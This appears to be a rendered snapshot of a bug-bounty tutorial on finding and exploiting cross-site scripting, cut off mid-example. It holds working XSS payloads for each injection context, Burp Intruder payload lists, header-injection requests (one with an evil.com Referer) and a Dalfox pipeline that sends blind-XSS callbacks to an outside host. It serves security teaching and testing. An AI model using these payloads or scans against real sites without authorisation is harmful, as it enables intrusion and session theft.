@@ -1,0 +1,1402 @@
+- generic [active] [ref=e1]:
+  - banner [ref=e2]:
+    - generic [ref=e4]:
+      - link "🛡️ Bug Bounty KB" [ref=e5] [cursor=pointer]:
+        - /url: /
+        - generic [ref=e6]: 🛡️
+        - generic [ref=e7]: Bug Bounty KB
+      - button "Toggle menu" [ref=e8] [cursor=pointer]:
+        - img [ref=e9]
+  - main [ref=e11]:
+    - article [ref=e14]:
+      - navigation [ref=e15]:
+        - link "Home" [ref=e16] [cursor=pointer]:
+          - /url: /
+        - generic [ref=e17]: /
+        - link "methodologies" [ref=e18] [cursor=pointer]:
+          - /url: /methodologies
+        - generic [ref=e19]: /
+        - link "web penetration" [ref=e20] [cursor=pointer]:
+          - /url: /methodologies/web-penetration
+      - generic [ref=e21]:
+        - heading "Complete XSS Discovery & Exploitation Methodology" [level=1] [ref=e22]
+        - generic [ref=e23]:
+          - generic [ref=e24]:
+            - img [ref=e25]
+            - text: 21 min read
+          - link "View Source" [ref=e27] [cursor=pointer]:
+            - /url: https://github.com/aw-junaid/bug-bounty/blob/main/methodologies/web%20penetration/xss.md
+            - img [ref=e28]
+            - text: View Source
+      - group [ref=e30]:
+        - generic "📋 Table of Contents (64 sections)" [ref=e31] [cursor=pointer]
+      - generic [ref=e32]:
+        - heading "Complete XSS Discovery & Exploitation Methodology" [level=1] [ref=e33]
+        - heading "Table of Contents" [level=2] [ref=e34]
+        - list [ref=e35]:
+          - listitem [ref=e36]:
+            - link "XSS Discovery Phases" [ref=e37] [cursor=pointer]:
+              - /url: "#xss-discovery-phases"
+          - listitem [ref=e38]:
+            - link "Reconnaissance & Target Mapping" [ref=e39] [cursor=pointer]:
+              - /url: "#reconnaissance--target-mapping"
+          - listitem [ref=e40]:
+            - link "Parameter Discovery" [ref=e41] [cursor=pointer]:
+              - /url: "#parameter-discovery"
+          - listitem [ref=e42]:
+            - link "Manual Testing Methodology" [ref=e43] [cursor=pointer]:
+              - /url: "#manual-testing-methodology"
+          - listitem [ref=e44]:
+            - link "Burp Suite XSS Testing" [ref=e45] [cursor=pointer]:
+              - /url: "#burp-suite-xss-testing"
+          - listitem [ref=e46]:
+            - link "Automated Tool Workflow" [ref=e47] [cursor=pointer]:
+              - /url: "#automated-tool-workflow"
+          - listitem [ref=e48]:
+            - link "Context-Based Payload Placement" [ref=e49] [cursor=pointer]:
+              - /url: "#context-based-payload-placement"
+          - listitem [ref=e50]:
+            - link "Complete Exploitation Examples" [ref=e51] [cursor=pointer]:
+              - /url: "#complete-exploitation-examples"
+          - listitem [ref=e52]:
+            - link "Real Attack Scenarios" [ref=e53] [cursor=pointer]:
+              - /url: "#real-attack-scenarios"
+          - listitem [ref=e54]:
+            - link "Blind XSS Methodology" [ref=e55] [cursor=pointer]:
+              - /url: "#blind-xss-methodology"
+          - listitem [ref=e56]:
+            - link "Reporting & Validation" [ref=e57] [cursor=pointer]:
+              - /url: "#reporting--validation"
+        - separator [ref=e58]
+        - heading "XSS Discovery Phases" [level=2] [ref=e59]
+        - code [ref=e61]:
+          - generic [ref=e62]: "Phase 1: Reconnaissance (30 min)"
+          - generic [ref=e63]: ├── Identify all input vectors
+          - generic [ref=e64]: ├── Map application structure
+          - generic [ref=e65]: └── Document user-controlled data flow
+          - generic [ref=e66]: "Phase 2: Parameter Discovery (1 hour)"
+          - generic [ref=e67]: ├── Find all parameters
+          - generic [ref=e68]: ├── Identify hidden fields
+          - generic [ref=e69]: ├── Discover API endpoints
+          - generic [ref=e70]: └── Test HTTP methods
+          - generic [ref=e71]: "Phase 3: Manual Testing (2-4 hours)"
+          - generic [ref=e72]: ├── Test each parameter with locator
+          - generic [ref=e73]: ├── Identify context (HTML/attribute/JS)
+          - generic [ref=e74]: ├── Verify filter behavior
+          - generic [ref=e75]: └── Confirm vulnerability
+          - generic [ref=e76]: "Phase 4: Automated Scanning (2-3 hours)"
+          - generic [ref=e77]: ├── Run Dalfox/XSpear/Gxss
+          - generic [ref=e78]: ├── Perform fuzzing
+          - generic [ref=e79]: ├── Blind XSS setup
+          - generic [ref=e80]: └── Validate findings
+          - generic [ref=e81]: "Phase 5: Exploitation (1 hour)"
+          - generic [ref=e82]: ├── Craft working payload
+          - generic [ref=e83]: ├── Test impact
+          - generic [ref=e84]: ├── Document proof of concept
+          - generic [ref=e85]: └── Report vulnerability
+        - separator [ref=e86]
+        - heading "Reconnaissance & Target Mapping" [level=2] [ref=e87]
+        - 'heading "Step 1: Identify All Input Vectors" [level=3] [ref=e88]'
+        - paragraph [ref=e89]:
+          - strong [ref=e90]: "What to look for:"
+        - list [ref=e91]:
+          - listitem [ref=e92]:
+            - text: URL parameters (
+            - code [ref=e93]: "?id=123"
+            - text: ","
+            - code [ref=e94]: "?q=search"
+            - text: )
+          - listitem [ref=e95]:
+            - text: POST form fields (
+            - code [ref=e96]: <input name="username">
+            - text: )
+          - listitem [ref=e97]:
+            - text: HTTP headers (
+            - code [ref=e98]: User-Agent
+            - text: ","
+            - code [ref=e99]: Referer
+            - text: ","
+            - code [ref=e100]: X-Forwarded-For
+            - text: )
+          - listitem [ref=e101]: Cookie values
+          - listitem [ref=e102]: File uploads (filename, content)
+          - listitem [ref=e103]: JSON/XML body parameters
+          - listitem [ref=e104]:
+            - text: Path parameters (
+            - code [ref=e105]: /user/123/profile
+            - text: )
+          - listitem [ref=e106]:
+            - text: Fragment identifiers (
+            - code [ref=e107]: "#section=home"
+            - text: )
+        - paragraph [ref=e108]:
+          - strong [ref=e109]: "Manual Discovery Method:"
+        - code [ref=e111]:
+          - generic [ref=e112]: "# Browse the application and use browser DevTools"
+          - generic [ref=e113]: "# Press F12 -> Network tab -> Submit forms and check requests"
+          - generic [ref=e114]: "# Example target: http://testphp.vulnweb.com/"
+          - generic [ref=e115]: "# Navigate to: http://testphp.vulnweb.com/listproducts.php?cat=1"
+          - generic [ref=e116]: "# Notice parameter: cat=1"
+        - paragraph [ref=e117]:
+          - strong [ref=e118]: "Using Burp Suite for Mapping:"
+        - code [ref=e120]:
+          - generic [ref=e121]: 1. Configure browser proxy to 127.0.0.1:8080
+          - generic [ref=e122]: 2. Enable "Intercept" in Burp
+          - generic [ref=e123]: 3. Browse all functionality
+          - generic [ref=e124]: 4. Right-click -> Send to Spider
+          - generic [ref=e125]: 5. Check "Target" -> "Site map"
+          - generic [ref=e126]: 6. Identify all parameters (highlighted in blue)
+        - 'heading "Step 2: Document Parameter Locations" [level=3] [ref=e127]'
+        - paragraph [ref=e128]: "Create a spreadsheet or document:"
+        - code [ref=e130]:
+          - generic [ref=e131]: Page URL,Parameter,Method,Location,Value Type,Context
+          - generic [ref=e132]: /search.php,q,GET,URL,string,Search box
+          - generic [ref=e133]: /login.php,username,POST,Body,string,Input field
+          - generic [ref=e134]: /profile.php,id,GET,URL,numeric,User ID
+          - generic [ref=e135]: /api/user,Authorization,GET,Header,token,JWT token
+        - paragraph [ref=e136]:
+          - strong [ref=e137]: "Real Example:"
+        - code [ref=e139]:
+          - generic [ref=e140]: "Target: http://testphp.vulnweb.com/listproducts.php?cat=1"
+          - generic [ref=e141]: "Parameter: cat"
+          - generic [ref=e142]: "Method: GET"
+          - generic [ref=e143]: "Location: URL query string"
+          - generic [ref=e144]: "Value: 1 (integer)"
+          - generic [ref=e145]: "Context appears: HTML body within <div> tags"
+        - separator [ref=e146]
+        - heading "Parameter Discovery" [level=2] [ref=e147]
+        - heading "Tool-Based Parameter Discovery" [level=3] [ref=e148]
+        - paragraph [ref=e149]:
+          - strong [ref=e150]: "Using ParamSpider:"
+        - code [ref=e152]:
+          - generic [ref=e153]: "# Install"
+          - generic [ref=e154]: git clone https://github.com/devanshbatham/ParamSpider
+          - generic [ref=e155]: cd ParamSpider
+          - generic [ref=e156]: pip install -r requirements.txt
+          - generic [ref=e157]: "# Scan domain"
+          - generic [ref=e158]: python3 paramspider.py --domain vulnweb.com --output vulnweb_params.txt
+          - generic [ref=e159]: "# Output includes:"
+          - generic [ref=e160]: "# http://vulnweb.com/search.php?q=FUZZ"
+          - generic [ref=e161]: "# http://vulnweb.com/product.php?id=FUZZ"
+          - generic [ref=e162]: "# http://vulnweb.com/profile.php?user=FUZZ"
+        - paragraph [ref=e163]:
+          - strong [ref=e164]: "Using Arjun:"
+        - code [ref=e166]:
+          - generic [ref=e167]: "# Install"
+          - generic [ref=e168]: pip install arjun
+          - generic [ref=e169]: "# Basic scan"
+          - generic [ref=e170]: arjun -u http://testphp.vulnweb.com/listproducts.php --get
+          - generic [ref=e171]: "# Output:"
+          - generic [ref=e172]: "# [?] Found parameters: cat, page, sort"
+        - paragraph [ref=e173]:
+          - strong [ref=e174]: "Using Burp Suite Parameter Discovery:"
+        - code [ref=e176]:
+          - generic [ref=e177]: 1. Send request to Intruder
+          - generic [ref=e178]: "2. Position: Add § after ? (http://example.com/?§)"
+          - generic [ref=e179]: "3. Payloads: Load parameter names wordlist"
+          - generic [ref=e180]: "(common.txt from SecLists: https://github.com/danielmiessler/SecLists)"
+          - generic [ref=e181]: 4. Attack -> Analyze results (200 responses with length difference)
+        - heading "Manual Parameter Testing" [level=3] [ref=e182]
+        - paragraph [ref=e183]:
+          - strong [ref=e184]: "Check for hidden inputs:"
+        - code [ref=e186]:
+          - generic [ref=e187]: <!-- View page source (Ctrl+U) -->
+          - generic [ref=e188]: "<!-- Look for: -->"
+          - generic [ref=e189]: <input type="hidden" name="csrf_token" value="...">
+          - generic [ref=e190]: <input type="hidden" name="user_id" value="...">
+          - generic [ref=e191]: <input type="hidden" name="debug" value="false">
+          - generic [ref=e192]: <!-- These can be manipulated -->
+        - paragraph [ref=e193]:
+          - strong [ref=e194]: "Check for unused parameters:"
+        - code [ref=e196]:
+          - generic [ref=e197]: "# Add random parameters"
+          - generic [ref=e198]: http://target.com/page.php?id=1&test=123
+          - generic [ref=e199]: http://target.com/page.php?id=1&xss=test
+          - generic [ref=e200]: "# Check if error messages reveal parameter usage"
+        - separator [ref=e201]
+        - heading "Manual Testing Methodology" [level=2] [ref=e202]
+        - 'heading "Phase 1: Initial Detection (Locator Payload)" [level=3] [ref=e203]'
+        - paragraph [ref=e204]:
+          - strong [ref=e205]: "Universal Locator (test all parameters):"
+        - code [ref=e207]:
+          - generic [ref=e208]: "'';!--\"<XSS>=&{()}"
+        - paragraph [ref=e209]:
+          - strong [ref=e210]: "Why this works:"
+        - list [ref=e211]:
+          - listitem [ref=e212]:
+            - text: Tests quote escaping (
+            - code [ref=e213]: "'"
+            - text: ","
+            - code [ref=e214]: "\""
+            - text: )
+          - listitem [ref=e215]:
+            - text: Tests comment breaking (
+            - code [ref=e216]: "!--"
+            - text: )
+          - listitem [ref=e217]:
+            - text: Tests tag injection (
+            - code [ref=e218]: <XSS>
+            - text: )
+          - listitem [ref=e219]:
+            - text: Tests HTML entities (
+            - code [ref=e220]: "&{()}"
+            - text: )
+        - paragraph [ref=e221]:
+          - strong [ref=e222]: "How to test each parameter:"
+        - code [ref=e224]:
+          - generic [ref=e225]: "Step 1: Find all parameters"
+          - generic [ref=e226]: "Step 2: Replace value with locator"
+          - generic [ref=e227]: "Step 3: Submit request"
+          - generic [ref=e228]: "Step 4: View source (Ctrl+U)"
+          - generic [ref=e229]: "Step 5: Search for \"<XSS>\""
+          - generic [ref=e230]: "Step 6: Identify where your input appears"
+        - paragraph [ref=e231]:
+          - strong [ref=e232]: "Real Example:"
+        - code [ref=e234]:
+          - generic [ref=e235]: "# Target URL"
+          - generic [ref=e236]: http://testphp.vulnweb.com/listproducts.php?cat=1
+          - generic [ref=e237]: "# Modified URL"
+          - generic [ref=e238]: "http://testphp.vulnweb.com/listproducts.php?cat='';!--\"<XSS>=&{()}"
+          - generic [ref=e239]: "# View source and search for \"<XSS>\""
+          - generic [ref=e240]: "# If you find it, note the context"
+        - 'heading "Phase 2: Context Identification" [level=3] [ref=e241]'
+        - paragraph [ref=e242]:
+          - strong [ref=e243]: "Check where your input appears in source code:"
+        - paragraph [ref=e244]:
+          - strong [ref=e245]: "Context 1: Between HTML tags"
+        - code [ref=e247]:
+          - generic [ref=e248]: <!-- Your input appears here -->
+          - generic [ref=e249]: <div>USER INPUT</div>
+          - generic [ref=e250]: <h1>USER INPUT</h1>
+          - generic [ref=e251]: <p>USER INPUT</p>
+        - paragraph [ref=e252]:
+          - strong [ref=e253]: "Payload:"
+          - code [ref=e254]: <script>alert(1)</script>
+        - paragraph [ref=e255]:
+          - strong [ref=e256]: "Context 2: Inside HTML attribute (double-quoted)"
+        - code [ref=e258]:
+          - generic [ref=e259]: <input value="USER INPUT">
+          - generic [ref=e260]: <div class="USER INPUT">
+          - generic [ref=e261]: <a href="USER INPUT">
+        - paragraph [ref=e262]:
+          - strong [ref=e263]: "Payload:"
+          - code [ref=e264]: "\" onmouseover=\"alert(1)\""
+        - paragraph [ref=e265]:
+          - strong [ref=e266]: "Context 3: Inside HTML attribute (single-quoted)"
+        - code [ref=e268]:
+          - generic [ref=e269]: <input value='USER INPUT'>
+          - generic [ref=e270]: <div class='USER INPUT'>
+        - paragraph [ref=e271]:
+          - strong [ref=e272]: "Payload:"
+          - code [ref=e273]: "' onmouseover='alert(1)'"
+        - paragraph [ref=e274]:
+          - strong [ref=e275]: "Context 4: Inside JavaScript string"
+        - code [ref=e277]:
+          - generic [ref=e278]: <script>var user = "USER INPUT";</script>
+          - generic [ref=e279]: <script>var id = 'USER INPUT';</script>
+        - paragraph [ref=e280]:
+          - strong [ref=e281]: "Payload:"
+          - code [ref=e282]: "\"; alert(1);//"
+          - text: or
+          - code [ref=e283]: "'; alert(1);//"
+        - paragraph [ref=e284]:
+          - strong [ref=e285]: "Context 5: Inside JavaScript code (no quotes)"
+        - code [ref=e287]:
+          - generic [ref=e288]: <script>var id = USER INPUT;</script>
+        - paragraph [ref=e289]:
+          - strong [ref=e290]: "Payload:"
+          - code [ref=e291]: 1; alert(1);
+        - paragraph [ref=e292]:
+          - strong [ref=e293]: "Context 6: Inside URL/href"
+        - code [ref=e295]:
+          - generic [ref=e296]: <a href="page.php?redirect=USER INPUT">
+          - generic [ref=e297]: <img src="USER INPUT">
+        - paragraph [ref=e298]:
+          - strong [ref=e299]: "Payload:"
+          - code [ref=e300]: javascript:alert(1)
+        - paragraph [ref=e301]:
+          - strong [ref=e302]: "Context 7: Inside CSS"
+        - code [ref=e304]:
+          - generic [ref=e305]: "<style>.header { background: url('USER INPUT'); }</style>"
+        - paragraph [ref=e306]:
+          - strong [ref=e307]: "Payload:"
+          - code [ref=e308]: "'); alert(1);//"
+        - paragraph [ref=e309]:
+          - strong [ref=e310]: "Context 8: Inside comment"
+        - code [ref=e312]:
+          - generic [ref=e313]: <!-- USER INPUT -->
+        - paragraph [ref=e314]:
+          - strong [ref=e315]: "Payload:"
+          - code [ref=e316]: "--><script>alert(1)</script><!--"
+        - 'heading "Phase 3: Filter Testing" [level=3] [ref=e317]'
+        - paragraph [ref=e318]:
+          - strong [ref=e319]: "Test if special characters are filtered/encoded:"
+        - code [ref=e321]:
+          - generic [ref=e322]: "# Test characters"
+          - generic [ref=e323]: "?param='"
+          - generic [ref=e324]: "?param=\""
+          - generic [ref=e325]: "?param=<"
+          - generic [ref=e326]: "?param=>"
+          - generic [ref=e327]: "?param=/"
+          - generic [ref=e328]: "?param=;"
+          - generic [ref=e329]: "?param=("
+          - generic [ref=e330]: "?param=)"
+          - generic [ref=e331]: "?param=*"
+          - generic [ref=e332]: "?param=-"
+          - generic [ref=e333]: "# Check response for:"
+          - generic [ref=e334]: "# - 403 Forbidden (WAF blocking)"
+          - generic [ref=e335]: "# - 500 Error (breakage)"
+          - generic [ref=e336]: "# - Encoding ( becomes %27)"
+          - generic [ref=e337]: "# - Stripping ( disappears)"
+          - generic [ref=e338]: "# - Escaping ( becomes \\')"
+        - paragraph [ref=e339]:
+          - strong [ref=e340]: "Example filter testing with Burp:"
+        - code [ref=e342]:
+          - generic [ref=e343]: 1. Send request to Intruder
+          - generic [ref=e344]: "2. Position: § around parameter value"
+          - generic [ref=e345]: "3. Payloads: Special characters list"
+          - generic [ref=e346]: 4. Attack -> Check responses
+        - 'heading "Phase 4: Payload Crafting Based on Context" [level=3] [ref=e347]'
+        - paragraph [ref=e348]:
+          - strong [ref=e349]: "If between HTML tags:"
+        - code [ref=e351]:
+          - generic [ref=e352]: "Test: <script>alert(1)</script>"
+          - generic [ref=e353]: "Check: Does script execute?"
+          - generic [ref=e354]: "If not: Try <img src=x onerror=alert(1)>"
+          - generic [ref=e355]: "If not: Try <svg onload=alert(1)>"
+        - paragraph [ref=e356]:
+          - strong [ref=e357]: "If inside attribute:"
+        - code [ref=e359]:
+          - generic [ref=e360]: "Test: \" onmouseover=\"alert(1)"
+          - generic [ref=e361]: "Check: Do you need to close the tag?"
+          - generic [ref=e362]: "If attribute is in tag with other attributes:"
+          - generic [ref=e363]: "\" autofocus onfocus=\"alert(1)"
+        - paragraph [ref=e364]:
+          - strong [ref=e365]: "If inside JavaScript:"
+        - code [ref=e367]:
+          - generic [ref=e368]: "Test: \"; alert(1);//"
+          - generic [ref=e369]: "Check: Are quotes escaped?"
+          - generic [ref=e370]: "If yes: Try \\'; alert(1);//"
+        - 'heading "Phase 5: Verification" [level=3] [ref=e371]'
+        - paragraph [ref=e372]:
+          - strong [ref=e373]: "Confirm execution with distinct alert:"
+        - code [ref=e375]:
+          - generic [ref=e376]: // Use different numbers for different vectors
+          - generic [ref=e377]: alert(1337)
+          - generic [ref=e378]: alert('XSS_FOUND_1')
+          - generic [ref=e379]: alert(document.domain)
+          - generic [ref=e380]: console.log('XSS_Test')
+        - paragraph [ref=e381]:
+          - strong [ref=e382]: "Create proof of concept:"
+        - code [ref=e384]:
+          - generic [ref=e385]: <!-- Save as poc.html -->
+          - generic [ref=e386]: <html>
+          - generic [ref=e387]: <body>
+          - generic [ref=e388]: <iframe src="http://target.com/vuln.php?param=PAYLOAD"></iframe>
+          - generic [ref=e389]: </body>
+          - generic [ref=e390]: </html>
+        - separator [ref=e391]
+        - heading "Burp Suite XSS Testing" [level=2] [ref=e392]
+        - heading "Complete Burp Workflow" [level=3] [ref=e393]
+        - 'heading "Step 1: Setup and Intercept" [level=4] [ref=e394]'
+        - code [ref=e396]:
+          - generic [ref=e397]: 1. Open Burp Suite
+          - generic [ref=e398]: "2. Proxy -> Options -> Add: 127.0.0.1:8080"
+          - generic [ref=e399]: 3. Configure browser to use proxy
+          - generic [ref=e400]: 4. Proxy -> Intercept -> Turn on
+          - generic [ref=e401]: 5. Browse target application
+          - generic [ref=e402]: 6. Capture each request
+        - 'heading "Step 2: Send to Repeater" [level=4] [ref=e403]'
+        - code [ref=e405]:
+          - generic [ref=e406]: Right-click intercepted request -> Send to Repeater (Ctrl+R)
+          - generic [ref=e407]: Now you can manually test each parameter
+        - 'heading "Step 3: Manual Testing in Repeater" [level=4] [ref=e408]'
+        - paragraph [ref=e409]:
+          - strong [ref=e410]: "Example Request:"
+        - code [ref=e412]:
+          - generic [ref=e413]: GET /listproducts.php?cat=1 HTTP/1.1
+          - generic [ref=e414]: "Host: testphp.vulnweb.com"
+          - generic [ref=e415]: "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+          - generic [ref=e416]: "Accept: text/html,application/xhtml+xml"
+          - generic [ref=e417]: "Accept-Language: en-US,en;q=0.9"
+          - generic [ref=e418]: "Cookie: PHPSESSID=abc123"
+          - generic [ref=e419]: "Connection: keep-alive"
+        - paragraph [ref=e420]:
+          - strong [ref=e421]: "Test modifications in Repeater:"
+        - code [ref=e423]:
+          - generic [ref=e424]: "# Test 1: Basic script"
+          - generic [ref=e425]: GET /listproducts.php?cat=<script>alert(1)</script> HTTP/1.1
+          - generic [ref=e426]: "# Test 2: SVG onload"
+          - generic [ref=e427]: GET /listproducts.php?cat="><svg/onload=alert(1)> HTTP/1.1
+          - generic [ref=e428]: "# Test 3: Event handler"
+          - generic [ref=e429]: GET /listproducts.php?cat=" onmouseover="alert(1) HTTP/1.1
+          - generic [ref=e430]: "# Click \"Send\" each time"
+          - generic [ref=e431]: "# Check \"Render\" tab to see visual result"
+        - 'heading "Step 4: Intruder for Fuzzing" [level=4] [ref=e432]'
+        - code [ref=e434]:
+          - generic [ref=e435]: 1. Send request to Intruder (Ctrl+I)
+          - generic [ref=e436]: "2. Positions tab: Clear §, then add around parameter value"
+          - generic [ref=e437]: GET /listproducts.php?cat=§1§ HTTP/1.1
+          - generic [ref=e438]: "3. Payloads tab: Load XSS payload list"
+          - generic [ref=e439]: "4. Resource pool: Set threads to 5-10"
+          - generic [ref=e440]: 5. Start attack
+          - generic [ref=e441]: 6. Sort by Status Code, Length
+          - generic [ref=e442]: 7. Click each response to check execution
+        - paragraph [ref=e443]:
+          - strong [ref=e444]: "Payload list for Intruder:"
+        - code [ref=e446]:
+          - generic [ref=e447]: <script>alert(1)</script>
+          - generic [ref=e448]: <svg/onload=alert(1)>
+          - generic [ref=e449]: "\"><svg/onload=alert(1)>"
+          - generic [ref=e450]: <img src=x onerror=alert(1)>
+          - generic [ref=e451]: "\" onmouseover=\"alert(1)"
+          - generic [ref=e452]: "' onmouseover='alert(1)"
+          - generic [ref=e453]: javascript:alert(1)
+          - generic [ref=e454]: <iframe src="javascript:alert(1)">
+          - generic [ref=e455]: <details open ontoggle=alert(1)>
+        - 'heading "Step 5: Scanner (Professional Only)" [level=4] [ref=e456]'
+        - code [ref=e458]:
+          - generic [ref=e459]: 1. Right-click request -> Do an active scan
+          - generic [ref=e460]: 2. Burp will automatically test for XSS
+          - generic [ref=e461]: 3. Check "Scanner" -> "Issue activity" for findings
+          - generic [ref=e462]: 4. Review each finding manually
+        - heading "Header Injection Testing in Burp" [level=3] [ref=e463]
+        - paragraph [ref=e464]:
+          - strong [ref=e465]: "Test User-Agent header:"
+        - code [ref=e467]:
+          - generic [ref=e468]: GET /page.php HTTP/1.1
+          - generic [ref=e469]: "Host: target.com"
+          - generic [ref=e470]: "User-Agent: <script>alert(1)</script>"
+          - generic [ref=e471]: "Cookie: session=abc"
+        - paragraph [ref=e472]:
+          - strong [ref=e473]: "How to modify:"
+        - code [ref=e475]:
+          - generic [ref=e476]: 1. Intercept request
+          - generic [ref=e477]: 2. Change User-Agent value
+          - generic [ref=e478]: 3. Forward and check response
+          - generic [ref=e479]: 4. If User-Agent reflected, test payloads
+        - paragraph [ref=e480]:
+          - strong [ref=e481]: "Test Referer header:"
+        - code [ref=e483]:
+          - generic [ref=e484]: GET /page.php HTTP/1.1
+          - generic [ref=e485]: "Host: target.com"
+          - generic [ref=e486]: "Referer: https://evil.com\"><script>alert(1)</script>"
+        - paragraph [ref=e487]:
+          - strong [ref=e488]: "Test Cookie values:"
+        - code [ref=e490]:
+          - generic [ref=e491]: GET /page.php HTTP/1.1
+          - generic [ref=e492]: "Host: target.com"
+          - generic [ref=e493]: "Cookie: session=abc\"><script>alert(1)</script>"
+        - heading "Header Fuzzing with Intruder" [level=3] [ref=e494]
+        - code [ref=e496]:
+          - generic [ref=e497]: 1. Send request to Intruder
+          - generic [ref=e498]: "2. Positions: Add § around header value"
+          - generic [ref=e499]: "User-Agent: §Mozilla/5.0§"
+          - generic [ref=e500]: "3. Payloads: XSS payloads"
+          - generic [ref=e501]: 4. Attack -> Check responses
+        - separator [ref=e502]
+        - heading "Automated Tool Workflow" [level=2] [ref=e503]
+        - heading "Dalfox Workflow (Recommended)" [level=3] [ref=e504]
+        - paragraph [ref=e505]:
+          - strong [ref=e506]: "Installation:"
+        - code [ref=e508]:
+          - generic [ref=e509]: "# Go installation required"
+          - generic [ref=e510]: go install github.com/hahwul/dalfox/v2@latest
+          - generic [ref=e511]: "# Or download binary from releases"
+          - generic [ref=e512]: wget https://github.com/hahwul/dalfox/releases/download/v2.9.0/dalfox_2.9.0_linux_amd64.tar.gz
+          - generic [ref=e513]: tar -xzf dalfox_2.9.0_linux_amd64.tar.gz
+          - generic [ref=e514]: sudo mv dalfox /usr/local/bin/
+        - paragraph [ref=e515]:
+          - strong [ref=e516]: "Basic Usage:"
+        - code [ref=e518]:
+          - generic [ref=e519]: "# Single URL"
+          - generic [ref=e520]: dalfox url "http://testphp.vulnweb.com/listproducts.php?cat=1"
+          - generic [ref=e521]: "# With blind XSS callback"
+          - generic [ref=e522]: dalfox url "http://testphp.vulnweb.com/listproducts.php?cat=1" -b https://your-blind-server.xss.ht
+          - generic [ref=e523]: "# Multiple URLs from file"
+          - generic [ref=e524]: dalfox file urls.txt -b https://your-blind-server.xss.ht
+          - generic [ref=e525]: "# Pipe mode"
+          - generic [ref=e526]: echo "http://testphp.vulnweb.com/listproducts.php?cat=1" | dalfox pipe
+          - generic [ref=e527]: "# With custom cookie"
+          - generic [ref=e528]: dalfox url "http://testphp.vulnweb.com/listproducts.php?cat=1" --cookie "PHPSESSID=abc123"
+          - generic [ref=e529]: "# With custom headers"
+          - generic [ref=e530]: "dalfox url \"http://testphp.vulnweb.com/listproducts.php?cat=1\" --header \"X-Forwarded-For: 127.0.0.1\""
+        - paragraph [ref=e531]:
+          - strong [ref=e532]: "Expected Output:"
+        - code [ref=e534]:
+          - generic [ref=e535]: $ dalfox url "http://testphp.vulnweb.com/listproducts.php?cat=1"
+          - generic [ref=e536]: "[INF] [We Found Target] http://testphp.vulnweb.com/listproducts.php?cat=1"
+          - generic [ref=e537]: "[INF] [WAF] Not Detected"
+          - generic [ref=e538]: "[INF] [Param Analysis] cat=1 (type: reflection)"
+          - generic [ref=e539]: "[INF] [Starting Dalfox] Parameter: cat"
+          - generic [ref=e540]: "[POC][G][WEAK] http://testphp.vulnweb.com/listproducts.php?cat=<script>alert(1)</script>"
+          - generic [ref=e541]: "[POC][V][GET] http://testphp.vulnweb.com/listproducts.php?cat=\"><svg/onload=alert(45)>"
+          - generic [ref=e542]: "[POC][V][GET] http://testphp.vulnweb.com/listproducts.php?cat='-alert(1)-'"
+          - generic [ref=e543]: "[INF] Finished: 3 vulnerabilities found"
+        - heading "Gxss Workflow" [level=3] [ref=e544]
+        - paragraph [ref=e545]:
+          - strong [ref=e546]: "Installation:"
+        - code [ref=e548]:
+          - generic [ref=e549]: go install github.com/KathanP19/Gxss@latest
+        - paragraph [ref=e550]:
+          - strong [ref=e551]: "Usage for parameter discovery:"
+        - code [ref=e553]:
+          - generic [ref=e554]: "# Replace all parameters with FUZZ"
+          - generic [ref=e555]: echo "https://target.com/page.php?id=1&user=admin&page=2" | Gxss -c 100
+          - generic [ref=e556]: "# Output:"
+          - generic [ref=e557]: "# https://target.com/page.php?id=FUZZ&user=admin&page=2"
+          - generic [ref=e558]: "# https://target.com/page.php?id=1&user=FUZZ&page=2"
+          - generic [ref=e559]: "# https://target.com/page.php?id=1&user=admin&page=FUZZ"
+        - paragraph [ref=e560]:
+          - strong [ref=e561]: "Integration with waybackurls:"
+        - code [ref=e563]:
+          - generic [ref=e564]: "# Find URLs, extract parameters, test with dalfox"
+          - generic [ref=e565]: echo "vulnweb.com" | waybackurls | grep "=" | Gxss -c 50 | sort -u | dalfox pipe -b https://six2dez.xss.ht
+        - heading "Complete Automation Pipeline" [level=3] [ref=e566]
+        - code [ref=e568]:
+          - generic [ref=e569]: "#!/bin/bash"
+          - generic [ref=e570]: "# xss_pipeline.sh - Complete XSS discovery automation"
+          - generic [ref=e571]: TARGET="vulnweb.com"
+          - generic [ref=e572]: BLIND_URL="https://six2dez.xss.ht"
+          - generic [ref=e573]: echo "[1] Finding URLs with waybackurls"
+          - generic [ref=e574]: echo $TARGET | waybackurls > all_urls.txt
+          - generic [ref=e575]: echo "[2] Filtering URLs with parameters"
+          - generic [ref=e576]: grep "=" all_urls.txt > param_urls.txt
+          - generic [ref=e577]: echo "[3] Running Gxss to mark parameters"
+          - generic [ref=e578]: cat param_urls.txt | Gxss -c 100 > marked_urls.txt
+          - generic [ref=e579]: echo "[4] Testing with Dalfox"
+          - generic [ref=e580]: cat marked_urls.txt | dalfox pipe -b $BLIND_URL -o results.txt
+          - generic [ref=e581]: echo "[5] Extracting confirmed vulnerabilities"
+          - generic [ref=e582]: grep "POC" results.txt > confirmed_xss.txt
+          - generic [ref=e583]: echo "[6] Results saved to confirmed_xss.txt"
+          - generic [ref=e584]: cat confirmed_xss.txt
+        - separator [ref=e585]
+        - heading "Context-Based Payload Placement" [level=2] [ref=e586]
+        - heading "Where to Put Payloads - Complete Reference" [level=3] [ref=e587]
+        - heading "1. URL Parameters (GET requests)" [level=4] [ref=e588]
+        - paragraph [ref=e589]:
+          - strong [ref=e590]: "Location:"
+          - code [ref=e591]: "?parameter=PAYLOAD"
+        - paragraph [ref=e592]:
+          - strong [ref=e593]: "Example URL:"
+        - code [ref=e595]:
+          - generic [ref=e596]: http://testphp.vulnweb.com/listproducts.php?cat=PAYLOAD
+          - generic [ref=e597]: http://testphp.vulnweb.com/search.php?q=PAYLOAD
+          - generic [ref=e598]: http://testphp.vulnweb.com/product.php?id=PAYLOAD
+        - paragraph [ref=e599]:
+          - strong [ref=e600]: "Test Payloads:"
+        - code [ref=e602]:
+          - generic [ref=e603]: http://testphp.vulnweb.com/listproducts.php?cat=<script>alert(1)</script>
+          - generic [ref=e604]: http://testphp.vulnweb.com/listproducts.php?cat="><svg/onload=alert(1)>
+          - generic [ref=e605]: http://testphp.vulnweb.com/listproducts.php?cat='-alert(1)-'
+        - heading "2. Form Fields (POST requests)" [level=4] [ref=e606]
+        - paragraph [ref=e607]:
+          - strong [ref=e608]: "Location:"
+          - text: Form data in request body
+        - paragraph [ref=e609]:
+          - strong [ref=e610]: "Example POST request:"
+        - code [ref=e612]:
+          - generic [ref=e613]: POST /search.php HTTP/1.1
+          - generic [ref=e614]: "Host: testphp.vulnweb.com"
